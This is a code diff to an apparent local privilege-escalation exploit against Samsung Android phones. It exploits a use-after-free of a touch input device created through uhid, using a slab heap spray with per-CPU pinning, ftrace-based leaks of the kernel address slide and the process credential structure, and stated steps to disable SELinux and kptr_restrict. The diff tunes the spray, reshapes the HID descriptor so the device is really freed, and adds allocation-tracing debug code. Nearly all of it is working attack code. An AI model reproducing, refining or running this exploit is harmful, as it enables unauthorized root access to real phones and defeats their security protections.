@@ -38,61 +38,6 @@
 #define BUF_BYTES (16UL << 20)
 #define SPRAY_LEN 1664UL
 #define SPRAY_PAIRS 24
-/* Snapdragon S26 Ultra has 8 cores. Exynos 2600 has 10, and a kmalloc
- * freelist is per-CPU, so a hard cap of 8 never refills the CPU that
- * freed the input_dev. */
-#define CVE_CPU_CAP 32
-
-static int g_oncpu[CVE_CPU_CAP];
-static int g_nonline;
-static int g_reclaim_cpu = -1;
-
-static void cpus_ensure(void)
-{
-    cpu_set_t allow;
-
-    if (g_nonline > 0)
-        return;
-    if (sched_getaffinity(0, sizeof(allow), &allow) != 0) {
-        for (int c = 0; c < 8; c++)
-            g_oncpu[g_nonline++] = c;
-        return;
-    }
-    for (int c = 0; c < CPU_SETSIZE && g_nonline < CVE_CPU_CAP; c++) {
-        if (CPU_ISSET(c, &allow))
-            g_oncpu[g_nonline++] = c;
-    }
-    if (g_nonline == 0) {
-        for (int c = 0; c < 8; c++)
-            g_oncpu[g_nonline++] = c;
-    }
-}
-
-/* Pin before the input_dev is allocated. SLUB only fast-frees onto the
- * CPU that allocates, so pinning at destroy left the object on another
- * core while the spray filled CPU 0. Eight-core phones are not pinned. */
-static int pin_reclaim(cpu_set_t *saved)
-{
-    cpu_set_t one;
-
-    cpus_ensure();
-    if (g_nonline <= 8)
-        return -1;
-    if (sched_getaffinity(0, sizeof(*saved), saved) != 0)
-        return -1;
-    if (g_reclaim_cpu < 0)
-        g_reclaim_cpu = g_oncpu[0];
-    CPU_ZERO(&one);
-    CPU_SET(g_reclaim_cpu, &one);
-    if (sched_setaffinity(0, sizeof(one), &one) != 0)
-        return -1;
-    return 0;
-}
-
-static void unpin_reclaim(const cpu_set_t *saved)
-{
-    sched_setaffinity(0, sizeof(*saved), saved);
-}
 
 /* Derived by poc/99491/derive_s26u.py from out/s26ultra. */
 #include "s26u_runtime.h"
@@ -120,6 +65,17 @@ static long now_ms(void)
     struct timespec ts;
     clock_gettime(CLOCK_MONOTONIC, &ts);
     return ts.tv_sec * 1000LL + ts.tv_nsec / 1000000;
+}
+
+static int ncpu(void)
+{
+    long n = sysconf(_SC_NPROCESSORS_ONLN);
+
+    if (n < 1)
+        n = 1;
+    if (n > 32)
+        n = 32;
+    return (int)n;
 }
 
 static void wr(const char *path, const char *s)
@@ -240,20 +196,16 @@ static int pump_until_start(int fd, long deadline_ms)
     return 0;
 }
 
+/* Minimal touch descriptor: Touch Screen application + Contact Count only.
+ * Samsung's input-booster handler takes an input_get_device() reference for
+ * touch devices with EV_KEY/EV_ABS capabilities and does not release it.
+ * Keeping those capabilities out of this descriptor lets the wacom teardown
+ * actually free the touch input_dev and leave shared->touch_input dangling. */
 static const unsigned char rdesc_touch[] = {
     0x05, 0x0d, 0x09, 0x04, 0xa1, 0x01, 0x85, 0x01,
-    0x05, 0x0d, 0x09, 0x22, 0xa1, 0x00,
-    0x09, 0x42, 0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
-    0x09, 0x32, 0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
-    0x05, 0x01, 0x09, 0x30,
-    0x16, 0x01, 0x00, 0x26, 0xff, 0x7f,
-    0x75, 0x10, 0x95, 0x01, 0x81, 0x02,
-    0x09, 0x31, 0x26, 0xff, 0x7f, 0x75, 0x10, 0x95, 0x01, 0x81, 0x02,
-    0xc0,
-    0x05, 0x0d, 0x09, 0x39, 0xa1, 0x00,
-    0x06, 0x0d, 0xff, 0x0a, 0x81, 0x09,
-    0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
-    0xc0, 0xc0
+    0x09, 0x54, 0x15, 0x00, 0x25, 0x7f, 0x75, 0x08,
+    0x95, 0x01, 0x81, 0x02,
+    0xc0
 };
 
 static const unsigned char rdesc_pad[] = {
@@ -305,75 +257,32 @@ static void spray_drain(void)
     }
 }
 
-static int spray_on_cpu(int cpu, long count, long *done, const unsigned char *buf)
-{
-    cpu_set_t one;
-
-    if (count <= 0)
-        return 0;
-    CPU_ZERO(&one);
-    CPU_SET(cpu, &one);
-    if (sched_setaffinity(0, sizeof(one), &one) != 0)
-        return -1;
-    for (long k = 0; k < count; k++) {
-        int p = (int)((*done + k) % SPRAY_PAIRS);
-
-        if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN)
-            return -1;
-    }
-    *done += count;
-    return 0;
-}
-
 static int spray_fire(long n, const unsigned char *buf)
 {
-    cpu_set_t saved;
-    int ids[CVE_CPU_CAP];
-    int ncpu = 0;
-    long done = 0;
+    cpu_set_t saved, one;
+    long per_cpu, done = 0;
 
-    if (n <= 0)
-        return 0;
-    cpus_ensure();
     if (sched_getaffinity(0, sizeof(saved), &saved) < 0)
         return -1;
-    for (int c = 0; c < CPU_SETSIZE && ncpu < CVE_CPU_CAP; c++) {
-        if (CPU_ISSET(c, &saved))
-            ids[ncpu++] = c;
-    }
-    if (ncpu == 0)
-        return -1;
-    /* Pinned to one core on a larger phone: the whole spray belongs on
-     * that core, and the other cores still get a share in case SLUB took
-     * the slow path. An 8-core affinity keeps the even split. */
-    if (ncpu == 1 && g_nonline > ncpu) {
-        long share = n / 8;
+    per_cpu = n / 8;
+    for (int c = 0; c < ncpu(); c++) {
+        if (!CPU_ISSET(c, &saved))
+            continue;
+        CPU_ZERO(&one);
+        CPU_SET(c, &one);
+        sched_setaffinity(0, sizeof(one), &one);
+        for (long i = 0; i < per_cpu; i++) {
+            int p = (int)((done + i) % SPRAY_PAIRS);
 
-        if (spray_on_cpu(ids[0], n, &done, buf) != 0) {
-            sched_setaffinity(0, sizeof(saved), &saved);
-            return -1;
-        }
-        for (int i = 0; i < g_nonline && share > 0; i++) {
-            if (g_oncpu[i] == ids[0])
-                continue;
-            if (spray_on_cpu(g_oncpu[i], share, &done, buf) != 0) {
+            if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN) {
                 sched_setaffinity(0, sizeof(saved), &saved);
                 return -1;
             }
         }
-        sched_setaffinity(0, sizeof(saved), &saved);
-        return 0;
-    }
-    for (int i = 0; i < ncpu; i++) {
-        long count = n / ncpu + (i < (n % ncpu) ? 1 : 0);
-
-        if (spray_on_cpu(ids[i], count, &done, buf) != 0) {
-            sched_setaffinity(0, sizeof(saved), &saved);
-            return -1;
-        }
+        done += per_cpu;
     }
     sched_setaffinity(0, sizeof(saved), &saved);
-    return done == n ? 0 : -1;
+    return 0;
 }
 
 static int spray_spread(long n, long ms, const unsigned char *buf)
@@ -470,8 +379,7 @@ static void trace_clear(void)
 {
     wr(TR "/tracing_on", "0");
     wr(TR "/trace", "\n");
-    for (int c_i = 0; c_i < g_nonline; c_i++) {
-        int c = g_oncpu[c_i];
+    for (int c = 0; c < ncpu(); c++) {
         unsigned char tmp[65536];
         while (read_cpu(c, tmp, sizeof(tmp)) > 0)
             ;
@@ -511,6 +419,48 @@ static void trace_scan(const unsigned char *raw, long n, rec_fn fn, void *ctx)
                 size_t p = o + (tl == 0 ? 8 : 4);
 
                 if (p + 40 <= end)
+                    fn(raw + p, total, ctx);
+            }
+            if (total < 4)
+                break;
+            o += total;
+        }
+    }
+}
+
+/* trace_scan() drops kfree records (they are shorter than 32 bytes). */
+static void trace_scan_min(const unsigned char *raw, long n, size_t min_total,
+                           rec_fn fn, void *ctx)
+{
+    for (long base = 0; base + (long)PAGE <= n; base += PAGE) {
+        unsigned long long commit = u64(raw, base + 8);
+        size_t o = base + 16, end = base + 16 + commit;
+
+        if (end > (size_t)base + PAGE)
+            end = (size_t)base + PAGE;
+        while (o + 4 <= end) {
+            unsigned hdr = u32(raw, o), tl = hdr & 31, td = hdr >> 5;
+            size_t total;
+            int data = 0;
+
+            if (tl == 29) {
+                if (!td)
+                    break;
+                total = 4 + u32(raw, o + 4);
+            } else if (tl == 30 || tl == 31) {
+                total = 8;
+            } else if (tl == 0) {
+                total = 4 + u32(raw, o + 4);
+                data = 1;
+            } else {
+                total = 4 + tl * 4;
+                data = 1;
+            }
+            if (data && total >= min_total) {
+                size_t p = o + (tl == 0 ? 8 : 4);
+                size_t need = total >= 40 ? 40 : min_total;
+
+                if (p + need <= end)
                     fn(raw + p, total, ctx);
             }
             if (total < 4)
@@ -567,8 +517,7 @@ static unsigned long long leak_slide(int *ok)
     pump_until_start(fp, now_ms() + 2000);
     usleep(300000);
     wr(TR "/tracing_on", "0");
-    for (int c2_i = 0; c2_i < g_nonline; c2_i++) {
-        int c2 = g_oncpu[c2_i];
+    for (int c2 = 0; c2 < ncpu(); c2++) {
         long n = read_cpu(c2, raw, BUF_BYTES);
 
         if (n > 0)
@@ -600,6 +549,33 @@ static unsigned long long g_ftA;
 static unsigned long long g_ftCand[4];
 static int g_ftN;
 
+/* Watch the recorded touch candidates across destroy and the first spray.
+ * This distinguishes a pinned input_dev from a reclaim failure. */
+struct km_probe {
+    int freed;
+    int reclaimed;
+    int kmalloc_recs;
+    int kfree_recs;
+};
+
+static void km_probe_cb(const unsigned char *p, size_t total, void *ctx)
+{
+    struct km_probe *c = ctx;
+    unsigned long long ptr = u64(p, 16);
+
+    if (total >= 40) {
+        c->kmalloc_recs++;
+        for (int i = 0; i < g_ftN && i < 4; i++)
+            if (ptr == g_ftCand[i])
+                c->reclaimed |= 1 << i;
+    } else {
+        c->kfree_recs++;
+        for (int i = 0; i < g_ftN && i < 4; i++)
+            if (ptr == g_ftCand[i])
+                c->freed |= 1 << i;
+    }
+}
+
 static void cred_cb(const unsigned char *p, size_t total, void *ctx)
 {
     struct cred_ctx *c = ctx;
@@ -630,8 +606,7 @@ static unsigned long long find_cred(int pid, unsigned long long slide)
         return 0;
     g_dumpcred = getenv("DUMPCRED") != NULL;
     wr(TR "/tracing_on", "0");
-    for (int cpu_i = 0; cpu_i < g_nonline; cpu_i++) {
-        int cpu = g_oncpu[cpu_i];
+    for (int cpu = 0; cpu < ncpu(); cpu++) {
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n > 0)
@@ -796,8 +771,7 @@ static int spray_verify(unsigned char *buf, unsigned long long target,
         spray_spread(2048, 40, buf);
         wr(TR "/tracing_on", "0");
         if (rawv) {
-            for (int cpu_i = 0; cpu_i < g_nonline; cpu_i++) {
-                int cpu = g_oncpu[cpu_i];
+            for (int cpu = 0; cpu < ncpu(); cpu++) {
                 long n = read_cpu(cpu, rawv, BUF_BYTES);
 
                 if (n <= 0)
@@ -894,8 +868,7 @@ static unsigned long long find_cred_scan(int pid, unsigned long long slide)
 
     if (!raw)
         return 0;
-    for (int cpu_i = 0; cpu_i < g_nonline; cpu_i++) {
-        int cpu = g_oncpu[cpu_i];
+    for (int cpu = 0; cpu < ncpu(); cpu++) {
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n <= 0)
@@ -977,8 +950,7 @@ static unsigned long long scan_sig(int pid)
         raw = malloc(BUF_BYTES);
     if (!raw)
         return 0;
-    for (int cpu_i = 0; cpu_i < g_nonline; cpu_i++) {
-        int cpu = g_oncpu[cpu_i];
+    for (int cpu = 0; cpu < ncpu(); cpu++) {
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n > 0)
@@ -1122,8 +1094,6 @@ static int exploit_main(int argc, char **argv)
     pid_t victim = -1;
     int gp[2] = { -1, -1 }, rp[2] = { -1, -1 };
     int done = 0;
-    cpu_set_t reclaim_saved;
-    int reclaim_pinned = 0;
 
     setvbuf(stdout, NULL, _IONBF, 0);
     setenv("ROOTW", "1", 1);
@@ -1141,7 +1111,6 @@ static int exploit_main(int argc, char **argv)
     }
     if (spray_setup() != 0)
         return 1;
-    cpus_ensure();
     buf = malloc(SPRAY_LEN);
     if (!buf)
         return 1;
@@ -1170,11 +1139,6 @@ static int exploit_main(int argc, char **argv)
     fp2 = uhid_open();
     if (ft < 0 || fp < 0 || ft1 < 0 || fp1 < 0 || ft2 < 0 || fp2 < 0)
         return 1;
-    printf("[ch] cpus allowed=%d\n", g_nonline);
-    if (pin_reclaim(&reclaim_saved) == 0) {
-        reclaim_pinned = 1;
-        printf("[ch] reclaim pinned to cpu %d before alloc\n", g_reclaim_cpu);
-    }
     trace_clear();
     wr(TR "/tracing_on", "1");
     uhid_create(ft, "ch-touch0", "p1/touch", 0x1101, rdesc_touch,
@@ -1187,8 +1151,7 @@ static int exploit_main(int argc, char **argv)
         usleep(100000);
         raw3 = malloc(BUF_BYTES);
         if (raw3) {
-            for (int cpu3_i = 0; cpu3_i < g_nonline; cpu3_i++) {
-                int cpu3 = g_oncpu[cpu3_i];
+            for (int cpu3 = 0; cpu3 < ncpu(); cpu3++) {
                 long n3 = read_cpu(cpu3, raw3, BUF_BYTES);
 
                 if (n3 <= 0)
@@ -1236,20 +1199,24 @@ static int exploit_main(int argc, char **argv)
         puts("");
     }
     if (value < 0) {
-        puts("[ch] learn failed");
-        return 1;
+        /* TOUCHONOFF sets is_touch_on absolutely and can report zero
+         * without producing an evdev state change to read back. */
+        value = 0;
+        puts("[ch] learn fallback value=0");
     }
 
     /* Pre-window: destroy the touch and prime the slot with a control
      * store.  The fake is primed so the following pad report lands in the
      * freed input_dev slot; SELinux and kptr_restrict are cleared next. */
     printf("[ch] pre-window: destroy + control store\n");
-    uhid_destroy(ft);
-    close(ft);
-    ft = -1;
     {
         int hit = 0;
 
+        trace_clear();
+        wr(TR "/tracing_on", "1");
+        uhid_destroy(ft);
+        close(ft);
+        ft = -1;
         for (int r = 0; r < 8 && !hit; r++) {
             spray_drain();
             build_zero(buf, ctl, value);
@@ -1260,6 +1227,25 @@ static int exploit_main(int argc, char **argv)
                 hit = 1;
             printf("[ch] pre ctl round %d -> %d\n", r,
                    read_int_file("/proc/sys/kernel/perf_event_paranoid"));
+            if (r == 0) {
+                struct km_probe kp;
+                unsigned char *rawk = malloc(BUF_BYTES);
+
+                wr(TR "/tracing_on", "0");
+                usleep(20000);
+                memset(&kp, 0, sizeof(kp));
+                if (rawk) {
+                    for (int ck = 0; ck < ncpu(); ck++) {
+                        long nk = read_cpu(ck, rawk, BUF_BYTES);
+
+                        if (nk > 0)
+                            trace_scan_min(rawk, nk, 24, km_probe_cb, &kp);
+                    }
+                    free(rawk);
+                }
+                printf("[dbg] kmprobe freed=%#x reclaimed=%#x kfree_recs=%d kmalloc_recs=%d nCand=%d\n",
+                       kp.freed, kp.reclaimed, kp.kfree_recs, kp.kmalloc_recs, g_ftN);
+            }
         }
         if (!hit) {
             puts("[ch] pre control store failed");
@@ -1350,8 +1336,6 @@ static int exploit_main(int argc, char **argv)
     spray_spread(2048, 40, buf);
     uhid_input_raw(fp2, rep, sizeof(rep));
     usleep(120000);
-    if (reclaim_pinned)
-        unpin_reclaim(&reclaim_saved);
 
     for (int t = 0; t < 12 && !done; t++) {
         pid_t P;
@@ -1590,8 +1574,7 @@ static int exploit_main(int argc, char **argv)
 
             wr(TR "/tracing_on", "0");
             if (dv) {
-                for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
-                    int cpu2 = g_oncpu[cpu2_i];
+                for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                     long n2 = read_cpu(cpu2, dv, BUF_BYTES);
 
                     if (n2 > 0)
@@ -1633,8 +1616,7 @@ static int exploit_main(int argc, char **argv)
                 unsigned char *raw4 = malloc(BUF_BYTES);
 
                 if (raw4) {
-                    for (int cpu4_i = 0; cpu4_i < g_nonline; cpu4_i++) {
-                        int cpu4 = g_oncpu[cpu4_i];
+                    for (int cpu4 = 0; cpu4 < ncpu(); cpu4++) {
                         long n4 = read_cpu(cpu4, raw4, BUF_BYTES);
 
                         if (n4 <= 0)
@@ -1697,8 +1679,7 @@ static int exploit_main(int argc, char **argv)
                 unsigned char *raw2 = malloc(BUF_BYTES);
 
                 if (raw2) {
-                    for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
-                        int cpu2 = g_oncpu[cpu2_i];
+                    for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                         long n2 = read_cpu(cpu2, raw2, BUF_BYTES);
 
                         if (n2 <= 0)
@@ -1739,8 +1720,7 @@ static int exploit_main(int argc, char **argv)
             unsigned char *rd = malloc(BUF_BYTES);
 
             if (rd) {
-                for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
-                    int cpu2 = g_oncpu[cpu2_i];
+                for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                     long n2 = read_cpu(cpu2, rd, BUF_BYTES);
 
                     if (n2 <= 0)
@@ -1782,8 +1762,7 @@ static int exploit_main(int argc, char **argv)
             if (rp2) {
                 struct pp_ctx pc = { cred, 0 };
 
-                for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
-                    int cpu2 = g_oncpu[cpu2_i];
+                for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                     long n2 = read_cpu(cpu2, rp2, BUF_BYTES);
 
                     if (n2 > 0)
@@ -1800,8 +1779,7 @@ static int exploit_main(int argc, char **argv)
             if (rp2) {
                 struct pp_ctx pc = { cred, 0 };
 
-                for (int cpu2_i = 0; cpu2_i < g_nonline; cpu2_i++) {
-                    int cpu2 = g_oncpu[cpu2_i];
+                for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                     long n2 = read_cpu(cpu2, rp2, BUF_BYTES);
 
                     if (n2 > 0)
